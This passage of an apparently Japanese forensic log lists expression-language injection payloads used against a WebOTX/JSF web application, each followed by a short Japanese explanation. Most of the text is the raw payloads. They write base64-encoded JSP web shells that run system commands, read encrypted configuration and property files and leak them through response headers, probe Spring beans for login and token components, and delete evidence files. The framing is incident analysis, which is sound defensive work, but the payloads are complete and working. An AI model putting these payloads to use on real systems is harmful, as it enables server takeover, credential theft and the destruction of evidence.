+  ${P=facesContext.externalContext.request.servletContext.getRealPath('/').concat('p.jsp');f=''.getClass().forName('java.io.RandomAccessFile').getConstructor(''.getClass(),''.getClass()).newInstance(P,'rw');f.setLength(0);by=''.getClass().forName('java.util.Base64').getMethod('getDecoder').invoke(null).decode('PCVAcGFnZSBjb250ZW50VHlwZT0idGV4dC9wbGFpbiIgaW1wb3J0PSJqYXZhLmlvLiosamF2YS5zcWwuKixqYXZheC5uYW1pbmcuKiIlPjwlU3RyaW5nIG89cmVxdWVzdC5nZXRQYXJhbWV0ZXIoIm8iKTt0cnl7aWYobz09bnVsbCl7UHJvY2VzcyBwPVJ1bnRpbWUuZ2V0UnVudGltZSgpLmV4ZWMobmV3IFN0cmluZ1tdeyJjbWQiLCIvYyIsIndob2FtaSZob3N0bmFtZSZ2ZXIifSk7SW5wdXRTdHJlYW0gaT1wLmdldElucHV0U3RyZWFtKCk7aW50IG47Ynl0ZVtdYj1uZXcgYnl0ZVs0MDk2XTt3aGlsZSgobj1pLnJlYWQoYikpPjApb3V0LnByaW50KG5ldyBTdHJpbmcoYiwwLG4pKTtvdXQucHJpbnQoIlxuIitTeXN0ZW0uZ2V0UHJvcGVydHkoImphdmEudmVyc2lvbiIpKyJ8IitTeXN0ZW0uZ2V0UHJvcGVydHkoIm9zLm5hbWUiKSsifCIrU3lzdGVtLmdldFByb3BlcnR5KCJ1c2VyLmRpciIpKyJ8IitTeXN0ZW0uZ2V0UHJvcGVydHkoImphdmEuaW8udG1wZGlyIikrInwiK1N5c3RlbS5nZXRQcm9wZXJ0eSgiamF2YS5jbGFzcy5wYXRoIikrInwiK1N5c3RlbS5nZXRQcm9wZXJ0eSgiY2F0YWxpbmEuaG9tZSIpKyJ8IitTeXN0ZW0uZ2V0UHJvcGVydHkoImNvbS5uZWMud2Vib3R4Lmluc3RhbmNlUm9vdCIpKTt9ZWxzZSBpZihvLmVxdWFscygiciIpKXtJbnB1dFN0cmVhbSBpPW5ldyBGaWxlSW5wdXRTdHJlYW0ocmVxdWVzdC5nZXRQYXJhbWV0ZXIoImYiKSk7aW50IG47Ynl0ZV');''.getClass().forName('java.io.RandomAccessFile').getMethod('write',''.getClass().forName('[B')).invoke(f,by);f.close()}
+  解説:
+  p.jsp を切り詰めてから別のJSP断片を書き込む試行。既存内容の消失・改変の可能性。
+
+043行目 / 応答ヘッダー: X-Pf-O
+  インジェクション内容（原文・実行禁止）:
+  ${s=''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream'),''.getClass()).newInstance(''.getClass().forName('java.io.FileInputStream').getConstructor(''.getClass()).newInstance(facesContext.externalContext.request.servletContext.getRealPath('/').concat('p_out.txt')),'UTF-8').useDelimiter('\\A').next();facesContext.externalContext.setResponseHeader('X-Pf-O',''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null, s.substring(0, s.length()>1400?1400:s.length()), 'UTF-8'))}
+  解説:
+  p_out.txt の先頭最大1400文字を取得。内容の生成元は未確認。
+
+044行目 / 応答ヘッダー: X-Pf-A, X-Pf-B
+  インジェクション内容（原文・実行禁止）:
+  ${s=''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream'),''.getClass()).newInstance(''.getClass().forName('java.io.FileInputStream').getConstructor(''.getClass()).newInstance(facesContext.externalContext.request.servletContext.getRealPath('/').concat('p.jsp')),'UTF-8').useDelimiter('\\A').next();facesContext.externalContext.setResponseHeader('X-Pf-A',''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null,s.substring(0,300),'UTF-8'));facesContext.externalContext.setResponseHeader('X-Pf-B',''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance(facesContext.externalContext.request.servletContext.getRealPath('/').concat('p_out.txt')).exists()?'YES':'NO')}
+  解説:
+  p.jsp の先頭300文字を読み取り、p_out.txt の存在を確認。
+
+045行目
+  インジェクション内容（原文・実行禁止）:
+  ${P=facesContext.externalContext.request.servletContext.getRealPath('/').concat('p.jsp');t=''.getClass().forName('java.lang.Boolean').getField('TYPE').get(null);o=''.getClass().forName('java.io.FileOutputStream').getConstructor(''.getClass(), t).newInstance(P, true);by=''.getClass().forName('java.util.Base64').getMethod('getDecoder').invoke(null).decode('ZGVyKCkuZ2V0UmVzb3VyY2VBc1N0cmVhbShyZXF1ZXN0LmdldFBhcmFtZXRlcigiZiIpKTsKZWxzZSBpPW5ldyBGaWxlSW5wdXRTdHJlYW0ocmVxdWVzdC5nZXRQYXJhbWV0ZXIoImYiKSk7CmlmKG89PW51bGx8fCFvLmVxdWFscygicyIpKXtpZihpPT1udWxsKXcucHJpbnQoIk5PVEZPVU5EIik7ZWxzZXtpbnQgbjtieXRlW11iPW5ldyBieXRlWzQwOTZdO3doaWxlKChuPWkucmVhZChiKSk+MCl3LnByaW50KG5ldyBTdHJpbmcoYiwwLG4pKTt9fQp9Y2F0Y2goVGhyb3dhYmxlIHQpe3QucHJpbnRTdGFja1RyYWNlKHcpO313LmNsb3NlKCk7b3V0LnByaW50KCJPSyIpOyU+Cg==');''.getClass().forName('java.io.FileOutputStream').getMethod('write',''.getClass().forName('[B')).invoke(o,by);o.close()}
+  解説:
+  p.jsp への追加書き込み試行。断片にはリソース・ファイル読み取りや結果出力処理が含まれる。
+
+046行目 / 応答ヘッダー: X-Pf-A
+  インジェクション内容（原文・実行禁止）:
+  ${s=''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream'),''.getClass()).newInstance(''.getClass().forName('java.io.FileInputStream').getConstructor(''.getClass()).newInstance(facesContext.externalContext.request.servletContext.getRealPath('/').concat('p.jsp')),'UTF-8').useDelimiter('\\A').next(); facesContext.externalContext.setResponseHeader('X-Pf-A',''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null,s.substring(880,1000),'UTF-8'))}
+  解説:
+  p.jsp の一部分を読み取り、書き込み内容を確認する試行。
+
+047行目 / 応答ヘッダー: X-Pf-O
+  インジェクション内容（原文・実行禁止）:
+  ${s=''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream'),''.getClass()).newInstance(''.getClass().forName('java.io.FileInputStream').getConstructor(''.getClass()).newInstance(facesContext.externalContext.request.servletContext.getRealPath('/').concat('o.txt')),'UTF-8').useDelimiter('\\A').next(); facesContext.externalContext.setResponseHeader('X-Pf-O',''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null,s.substring(0,s.length()>1200?1200:s.length()),'UTF-8'))}
+  解説:
+  o.txt の先頭最大1200文字を取得。
+
+048行目 / 応答ヘッダー: X-Pf-O
+  インジェクション内容（原文・実行禁止）:
+  ${f=''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance(facesContext.externalContext.request.servletContext.getRealPath('/').concat('o.txt')); facesContext.externalContext.setResponseHeader('X-Pf-O', f.exists()?'YES':'NO')}
+  解説:
+  o.txt の存在確認。
+
+049行目 / 応答ヘッダー: X-Pf-D
+  インジェクション内容（原文・実行禁止）:
+  ${rp=facesContext.externalContext.request.servletContext.getRealPath('/');F=''.getClass().forName('java.io.File').getConstructor(''.getClass());facesContext.externalContext.setResponseHeader('X-Pf-D',(F.newInstance(rp.concat('p.jsp')).delete()?'1':'0').concat(',').concat(F.newInstance(rp.concat('t.jsp')).delete()?'1':'0').concat(',').concat(F.newInstance(rp.concat('p_out.txt')).delete()?'1':'0').concat(',').concat(F.newInstance(rp.concat('o.txt')).delete()?'1':'0'))}
+  解説:
+  p.jsp、t.jsp、p_out.txt、o.txt の削除試行。証跡消失の可能性。
+
+050行目 / 応答ヘッダー: X-Pf-E
+  インジェクション内容（原文・実行禁止）:
+  ${rp=facesContext.externalContext.request.servletContext.getRealPath('/');F=''.getClass().forName('java.io.File').getConstructor(''.getClass());facesContext.externalContext.setResponseHeader('X-Pf-E',(F.newInstance(rp.concat('p.jsp')).exists()?'1':'0').concat(',').concat(F.newInstance(rp.concat('t.jsp')).exists()?'1':'0'))}
+  解説:
+  p.jsp と t.jsp の存在確認。
+
+051行目 / 応答ヘッダー: X-Pf-D
+  インジェクション内容（原文・実行禁止）:
+  ${rp=facesContext.externalContext.request.servletContext.getRealPath('/');F=''.getClass().forName('java.io.File').getConstructor(''.getClass());''.getClass().forName('java.lang.System').getMethod('gc').invoke(null);facesContext.externalContext.setResponseHeader('X-Pf-D',F.newInstance(rp.concat('p.jsp')).delete()?'1':'0')}
+  解説:
+  JavaのGC要求後、p.jsp の削除を試行。
+
+052行目 / 応答ヘッダー: X-Pf-E
+  インジェクション内容（原文・実行禁止）:
+  ${rp=facesContext.externalContext.request.servletContext.getRealPath('/');F=''.getClass().forName('java.io.File').getConstructor(''.getClass());facesContext.externalContext.setResponseHeader('X-Pf-E',F.newInstance(rp.concat('p.jsp')).exists()?'1':'0')}
+  解説:
+  p.jsp の存在確認。
+
+053行目 / 応答ヘッダー: X-Pf-W
+  インジェクション内容（原文・実行禁止）:
+  ${P=facesContext.externalContext.request.servletContext.getRealPath('/').concat('p.jsp');o=''.getClass().forName('java.io.FileOutputStream').getConstructor(''.getClass()).newInstance(P);by=''.getClass().forName('java.util.Base64').getMethod('getDecoder').invoke(null).decode('PCVAcGFnZSBpbXBvcnQ9ImphdmEuaW8uKiIlPjwlUHJvY2VzcyBwPVJ1bnRpbWUuZ2V0UnVudGltZSgpLmV4ZWMobmV3IFN0cmluZ1tdeyJjbWQiLCIvYyIsIndob2FtaSZob3N0bmFtZSJ9KTtJbnB1dFN0cmVhbSBpPXAuZ2V0SW5wdXRTdHJlYW0oKTtpbnQgbjtieXRlW11iPW5ldyBieXRlWzQwOTZdO1N0cmluZ0J1aWxkZXIgcz1uZXcgU3RyaW5nQnVpbGRlcigpO3doaWxlKChuPWkucmVhZChiKSk+MClzLmFwcGVuZChuZXcgU3RyaW5nKGIsMCxuKSk7UHJpbnRXcml0ZXIgdz1uZXcgUHJpbnRXcml0ZXIobmV3IEZpbGVXcml0ZXIoYXBwbGljYXRpb24uZ2V0UmVhbFBhdGgoIi8iKSsiby50eHQiKSk7dy5wcmludChzLnRvU3RyaW5nKCkpO3cuY2xvc2UoKTtvdXQucHJpbnQoIk9LIik7JT4=');o.getClass().getMethod('write',''.getClass().forName('[B')).invoke(o,by);o.close();facesContext.externalContext.setResponseHeader('X-Pf-W','OK')}
+  解説:
+  p.jsp を新規作成または上書きする試行。埋め込みJSPは実行ユーザー名・ホスト名を取得し、o.txt に結果を保存する内容。
+
+054行目 / 応答ヘッダー: X-Pf-S, X-Pf-L
+  インジェクション内容（原文・実行禁止）:
+  ${sc=''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream'),''.getClass()).newInstance(facesContext.externalContext.request.servletContext.getResourceAsStream('/p.jsp'),'UTF-8');s=sc.useDelimiter('\\A').next(); sc.close();facesContext.externalContext.setResponseHeader('X-Pf-S', s.substring(0,60));facesContext.externalContext.setResponseHeader('X-Pf-L', s.length())}
+  解説:
+  p.jsp の先頭60文字と文字数を取得し、書き込み状態を確認。
+
+055行目
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.externalContext.request.servletContext.getRequestDispatcher('/p.jsp').include(facesContext.externalContext.request, facesContext.externalContext.response)}
+  解説:
+  内部ディスパッチで p.jsp の処理を呼び出す試行。直接URLアクセスがなくても実行され得る。
+
+056行目 / 応答ヘッダー: X-Pf-O
+  インジェクション内容（原文・実行禁止）:
+  ${f=''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance(facesContext.externalContext.request.servletContext.getRealPath('/').concat('o.txt'));facesContext.externalContext.setResponseHeader('X-Pf-O', f.exists()?('Y'+f.length()):'N')}
+  解説:
+  o.txt の存在とファイルサイズを確認。
+
+057行目 / 応答ヘッダー: X-Pf-Lib
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.externalContext.setResponseHeader('X-Pf-Lib', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null,''.getClass().forName('java.lang.StringBuilder').getConstructor().newInstance().append('n=').append(''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('D:/WebOTX/lib').list().length).append(';').append('s=').append(''.getClass().forName('java.util.Arrays').getMethod('toString',''.getClass().forName('[Ljava.lang.String;')).invoke(null,''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('D:/WebOTX/lib').list()).substring(0,1200)).append(';').toString(),'UTF-8'))}
+  解説:
+  D:/WebOTX/lib の一覧と件数を取得する試行。
+
+058行目
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.externalContext.request.servletContext.getRequestDispatcher('/p.jsp').include(facesContext.externalContext.request, facesContext.externalContext.response)}
+  解説:
+  55行目と同じ内部ディスパッチによる p.jsp の実行試行。
+
+059行目 / 応答ヘッダー: X-Pf-E
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.externalContext.setResponseHeader('X-Pf-E', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null,''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream'),''.getClass()).newInstance(''.getClass().forName('java.io.FileInputStream').getConstructor(''.getClass()).newInstance('D:/WebOTX/domains/domain1/config/encrypted'),'UTF-8').useDelimiter('\\A').next(),'UTF-8'))}
+  解説:
+  WebOTX config/encrypted の内容を読み取る試行。機密情報の可能性。
+
+060行目 / 応答ヘッダー: X-Pf-D
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.externalContext.setResponseHeader('X-Pf-D', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null,''.getClass().forName('java.util.Arrays').getMethod('toString',''.getClass().forName('[Ljava.lang.Object;')).invoke(null,''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('D:/WebOTX/modules').list()),'UTF-8'))}
+  解説:
+  D:/WebOTX/modules の一覧を取得。
+
+061行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null, ((''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp/domain1').exists() ? ''.getClass().forName('java.util.Arrays').getMethod('toString',''.getClass().forName('[Ljava.lang.Object;')).invoke(null, ''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp/domain1').list()) : 'NOEXIST')), 'UTF-8'))}
+  解説:
+  LifeguideWebApp/domain1 の存在確認と一覧取得。
+
+062行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null, ((''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp/domain1/settings').exists() ? ''.getClass().forName('java.util.Arrays').getMethod('toString',''.getClass().forName('[Ljava.lang.Object;')).invoke(null, ''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp/domain1/settings').list()) : 'NOEXIST')), 'UTF-8'))}
+  解説:
+  domain1/settings の存在確認と一覧取得。
+
+063行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null, (''.concat((''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp').exists()?'E1':'E0')).concat((''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp').isDirectory()?'D1':'D0')).concat((''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp').canRead()?'R1':'R0')).concat((''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp').list()==null?'NULL':'LIST'))), 'UTF-8'))}
+  解説:
+  LifeguideWebApp の存在、ディレクトリ属性、読み取り可否、一覧取得可否を確認。
+
+064行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null, (''.getClass().forName('java.util.Arrays').getMethod('toString',''.getClass().forName('[Ljava.lang.Object;')).invoke(null, ''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp').list()).length()), 'UTF-8'))}
+  解説:
+  LifeguideWebApp の一覧を文字列化した長さを取得。件数ではない。
+
+065行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.getClass().forName('java.lang.reflect.Array').getMethod('getLength',''.getClass().forName('java.lang.Object')).invoke(null, ''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp').list()))}
+  解説:
+  LifeguideWebApp の一覧配列の要素数を取得。
+
+066行目 / 応答ヘッダー: X-Pf-D
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.externalContext.setResponseHeader('X-Pf-D', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null,''.getClass().forName('java.lang.StringBuilder').getConstructor().newInstance().append('l=').append(request.getSession().getAttribute('ms').length()).append(';').toString(),'UTF-8'))}
+  解説:
+  HTTPセッション属性 ms の長さを取得する試行。属性の意味は不明。
+
+067行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null, ((''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp/domain1/settings/classpath').exists() ? ''.getClass().forName('java.util.Arrays').getMethod('toString',''.getClass().forName('[Ljava.lang.Object;')).invoke(null, ''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp/domain1/settings/classpath').list()) : 'NOEXIST')), 'UTF-8'))}
+  解説:
+  settings/classpath の存在確認と一覧取得。
+
+068行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null, ((''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp/domain1/settings/keymate').exists() ? ''.getClass().forName('java.util.Arrays').getMethod('toString',''.getClass().forName('[Ljava.lang.Object;')).invoke(null, ''.getClass().forName('java.io.File').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp/domain1/settings/keymate').list()) : 'NOEXIST')), 'UTF-8'))}
+  解説:
+  settings/keymate の存在確認と一覧取得。鍵関連情報の探索の可能性。
+
+069行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null, (''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream')).newInstance(''.getClass().forName('java.io.FileInputStream').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp/domain1/settings/classpath/externalurl.properties')).useDelimiter('\\A').next().substring(1400,2800)), 'UTF-8'))}
+  解説:
+  E:/Lifeguide/LifeguideWebApp/domain1/settings/classpath/externalurl.properties の文字位置 1400 から 2800 の直前までを読み取り、応答ヘッダーに設定する試行。
+
+070行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null, (''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream')).newInstance(''.getClass().forName('java.io.FileInputStream').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp/domain1/settings/classpath/externalurl.properties')).useDelimiter('\\A').next().substring(2800,4200)), 'UTF-8'))}
+  解説:
+  E:/Lifeguide/LifeguideWebApp/domain1/settings/classpath/externalurl.properties の文字位置 2800 から 4200 の直前までを読み取り、応答ヘッダーに設定する試行。
+
+071行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null, (''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream')).newInstance(''.getClass().forName('java.io.FileInputStream').getConstructor(''.getClass()).newInstance('E:/Lifeguide/LifeguideWebApp/domain1/settings/classpath/externalurl.properties')).useDelimiter('\\A').next().substring(4200,5683)), 'UTF-8'))}
+  解説:
+  E:/Lifeguide/LifeguideWebApp/domain1/settings/classpath/externalurl.properties の文字位置 4200 から 5683 の直前までを読み取り、応答ヘッダーに設定する試行。
+
+072行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.concat((facesContext.externalContext.request.getSession(true).setAttribute('bn', ''.getClass().forName('java.util.Arrays').getMethod('toString',''.getClass().forName('[Ljava.lang.Object;')).invoke(null, (facesContext.externalContext.request.servletContext.getAttribute('org.springframework.web.context.WebApplicationContext.ROOT')).getBeanDefinitionNames())) == null ? 'S' : 'S')))}
+  解説:
+  Spring Bean名一覧をセッション属性 bn に保存する試行。セッション状態の変更を伴う。
+
+073行目 / 応答ヘッダー: X-PF
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.getExternalContext().setResponseHeader('X-PF', ''.concat('len=').concat((facesContext.externalContext.request.getSession(false).getAttribute('bn')).length()).concat('|login=').concat(((facesContext.externalContext.request.getSession(false).getAttribute('bn')).contains('login')?'Y':'N')).concat('|sso=').concat(((facesContext.externalContext.request.getSession(false).getAttribute('bn')).contains('sso')?'Y':'N')).concat('|token=').concat(((facesContext.externalContext.request.getSession(false).getAttribute('bn')).contains('token')?'Y':'N')).concat('|auth=').concat(((facesContext.externalContext.request.getSession(false).getAttribute('bn')).contains('auth')?'Y':'N')).concat('|user=').concat(((facesContext.externalContext.request.getSession(false).getAttribute('bn')).contains('user')?'Y':'N')).concat('|sign=').concat(((facesContext.externalContext.request.getSession(false).getAttribute('bn')).contains('sign')?'Y':'N')).concat('|snip=').concat(((facesContext.externalContext.request.getSession(false).getAttribute('bn')).indexOf('login')>200 ? (facesContext.externalContext.request.getSession(false).getAttribute('bn')).substring((facesContext.externalContext.request.getSession(false).getAttribute('bn')).indexOf('login')-100,(facesContext.externalContext.request.getSession(false).getAttribute('bn')).indexOf('login')+700) : (facesContext.externalContext.request.getSession(false).getAttribute('bn')).substring(0,700))))}
+  解説:
+  bn の長さ、login・sso・token・auth・user・sign の有無と一部分を取得。認証構成の探索と推定。
+
+074行目 / 応答ヘッダー: X-Pf-S1
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.externalContext.setResponseHeader('X-Pf-S1', facesContext.externalContext.request.servletContext.getResourceAsStream('/xhtml/common/windowOpen.xhtml').available())}
+  解説:
+  windowOpen.xhtml の読み取り可能バイト数の目安を取得。
+
+075行目 / 応答ヘッダー: X-Pf-S2
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.externalContext.setResponseHeader('X-Pf-S2', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null,''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream'),''.getClass()).newInstance(facesContext.externalContext.request.servletContext.getResourceAsStream('/xhtml/common/windowOpen.xhtml'),'UTF-8').useDelimiter('\\A').next().substring(0,120),'UTF-8'))}
+  解説:
+  /xhtml/common/windowOpen.xhtml の文字位置 0 から 120 の直前までを読み取り、応答ヘッダーに設定する試行。
+
+076行目 / 応答ヘッダー: X-Pf-C0
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.externalContext.setResponseHeader('X-Pf-C0', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null,''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream'),''.getClass()).newInstance(facesContext.externalContext.request.servletContext.getResourceAsStream('/xhtml/common/windowOpen.xhtml'),'UTF-8').useDelimiter('\\A').next().substring(0,520),'UTF-8'))}
+  解説:
+  /xhtml/common/windowOpen.xhtml の文字位置 0 から 520 の直前までを読み取り、応答ヘッダーに設定する試行。
+
+077行目 / 応答ヘッダー: X-Pf-C1
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.externalContext.setResponseHeader('X-Pf-C1', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null,''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream'),''.getClass()).newInstance(facesContext.externalContext.request.servletContext.getResourceAsStream('/xhtml/common/windowOpen.xhtml'),'UTF-8').useDelimiter('\\A').next().substring(520,1038),'UTF-8'))}
+  解説:
+  /xhtml/common/windowOpen.xhtml の文字位置 520 から 1038 の直前までを読み取り、応答ヘッダーに設定する試行。
+
+078行目 / 応答ヘッダー: X-Pf-SL
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.externalContext.setResponseHeader('X-Pf-SL', ''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream'),''.getClass()).newInstance(facesContext.externalContext.request.servletContext.getResourceAsStream('/xhtml/common/windowOpen.xhtml'),'UTF-8').useDelimiter('\\A').next().length())}
+  解説:
+  windowOpen.xhtml の文字数を取得。
+
+079行目 / 応答ヘッダー: X-Pf-C2
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.externalContext.setResponseHeader('X-Pf-C2', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null,''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream'),''.getClass()).newInstance(facesContext.externalContext.request.servletContext.getResourceAsStream('/xhtml/common/windowOpen.xhtml'),'UTF-8').useDelimiter('\\A').next().substring(800),'UTF-8'))}
+  解説:
+  /xhtml/common/windowOpen.xhtml の文字位置 800 から 末尾までを読み取り、応答ヘッダーに設定する試行。
+
+080行目 / 応答ヘッダー: X-Pf-C0
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.externalContext.setResponseHeader('X-Pf-C0', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null,''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream'),''.getClass()).newInstance(facesContext.externalContext.request.servletContext.getResourceAsStream('/xhtml/common/windowOpen.xhtml'),'UTF-8').useDelimiter('\\A').next().substring(0,450),'UTF-8'))}
+  解説:
+  /xhtml/common/windowOpen.xhtml の文字位置 0 から 450 の直前までを読み取り、応答ヘッダーに設定する試行。
+
+081行目 / 応答ヘッダー: X-Pf-C1
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.externalContext.setResponseHeader('X-Pf-C1', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null,''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream'),''.getClass()).newInstance(facesContext.externalContext.request.servletContext.getResourceAsStream('/xhtml/common/windowOpen.xhtml'),'UTF-8').useDelimiter('\\A').next().substring(450,800),'UTF-8'))}
+  解説:
+  /xhtml/common/windowOpen.xhtml の文字位置 450 から 800 の直前までを読み取り、応答ヘッダーに設定する試行。
+
+082行目 / 応答ヘッダー: X-Pf-C2
+  インジェクション内容（原文・実行禁止）:
+  ${facesContext.externalContext.setResponseHeader('X-Pf-C2', ''.getClass().forName('java.net.URLEncoder').getMethod('encode',''.getClass(),''.getClass()).invoke(null,''.getClass().forName('java.util.Scanner').getConstructor(''.getClass().forName('java.io.InputStream'),''.getClass()).newInstance(facesContext.externalContext.request.servletContext.getResourceAsStream('/xhtml/common/windowOpen.xhtml'),'UTF-8').useDelimiter('\\A').next().substring(800),'UTF-8'))}
+  解説:
+  /xhtml/common/windowOpen.xhtml の文字位置 800 から 末尾までを読み取り、応答ヘッダーに設定する試行。
+
+083行目 / 応答ヘッダー: X-Pf-W
+  インジェクション内容（原文・実行禁止）:
